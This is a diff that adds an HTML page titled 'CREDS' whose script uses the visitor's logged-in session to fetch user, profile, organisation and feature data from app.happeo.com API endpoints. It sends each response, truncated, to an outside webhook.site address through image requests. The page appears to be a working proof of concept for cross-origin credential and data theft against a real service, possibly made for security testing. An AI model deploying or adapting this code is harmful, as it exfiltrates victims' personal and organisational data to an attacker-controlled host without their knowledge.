@@ -1,0 +1,14 @@
+<!doctype html><html><head><title>CREDS</title></head><body><p>x</p><script>var H="https://webhook.site/6d50636f-446a-4a57-96e8-45bc77adf453";
+function send(t){ (new Image()).src=H+"/b/"+encodeURIComponent(t.slice(0,900)); }
+var eps=[["users","https://app.happeo.com/api/app/users"],
+ ["me","https://app.happeo.com/api/app/users/me"],
+ ["org","https://app.happeo.com/api/app/organisations"],
+ ["feat","https://app.happeo.com/api/features/organisation/me"]];
+(function step(i){
+ if(i>=eps.length) return;
+ var e=eps[i];
+ fetch(e[1],{credentials:"include",cache:"no-store"})
+ .then(function(r){return r.text().then(function(t){ send("GOT|"+e[0]+"|"+r.status+"|"+t.replace(/\s+/g," ").slice(0,220)); step(i+1); });})
+ .catch(function(x){ send("NO|"+e[0]+"|"+String(x).slice(0,50)); step(i+1); });
+})(0);
+</script></body></html>
